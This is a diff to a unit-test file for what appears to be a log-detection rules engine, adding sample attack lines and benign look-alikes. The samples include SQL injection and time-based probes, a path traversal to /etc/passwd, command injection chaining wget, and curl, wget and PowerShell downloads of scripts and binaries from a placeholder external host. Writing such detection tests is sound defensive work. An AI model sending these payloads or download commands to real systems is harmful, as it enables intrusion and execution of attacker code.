@@ -30,6 +30,10 @@ ATTACKS = {
     "web.sqli": ["GET /item.php?id=1%27%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1",
                  "GET /p?id=1' AND SLEEP(5)-- HTTP/1.1"],
     "web.cmd": [f"GET /cgi-bin/x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1", "proc=cmd.exe /c whoami"],
+    # Z2: a downloader fetching a script or program, as a host logs the command (not chained in a request)
+    "exec.download": [f"sudo: jdoe : TTY=pts/0 ; COMMAND=/usr/bin/curl -s http://{EXT}/x0.sh",
+                      f"cmd=wget -q -O /tmp/a https://{EXT}/a.elf", f"wget http://{EXT}/tools/s.py -O /tmp/s.py",
+                      f"powershell iwr http://{EXT}/p.ps1 -OutFile p.ps1"],
     "web.traversal": ["GET /download?file=../../../../etc/passwd HTTP/1.1",
                       "GET /view?file=c:\\windows\\system32\\drivers\\etc\\hosts HTTP/1.1",
                       "GET /c:/windows/system32/cmd.exe HTTP/1.1"],
@@ -49,6 +53,7 @@ BENIGN = ["GET /union-station/select.html HTTP/1.1", f"sshd: Failed password for
           "GET /img/../logo.png HTTP/1.1", "the script ran at noon", "onboarding=1 step=2",
           "GET /docs/tar-guide.html HTTP/1.1", "secret=REDACTED",
           "docker run -u 1000:1000 img", "curl -s https://example.org/a; ls -T /tmp",
+          "curl -s https://example.org/status.json", "wget https://example.org/docs/install.html",
           # a JSON body's line breaks are the two characters \n (field digest v12: code naming curl, then -T)
           '{"content": "for t in (\'curl\', \'gzip\'):\\n    print(t)\\nrun(\'tar -T list\')"}',
 "curl -u jdoe:**** https://example.org/", "sort -u /tmp/a.txt",
@@ -70,6 +75,10 @@ class RulesTest(unittest.TestCase):
             for raw in raws:
                 with self.subTest(rid=rid, raw=raw):
                     self.assertIn(rid, rules.match(raw))
+
+    def test_a_download_chained_into_a_request_is_told_once(self):
+        # Z2: the command injection already tells it; the same event is not a second, download step
+        self.assertEqual(rules.match(f"GET /cgi-bin/x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"), ["web.cmd"])
 
     def test_benign_look_alikes_match_nothing(self):
         for raw in BENIGN:
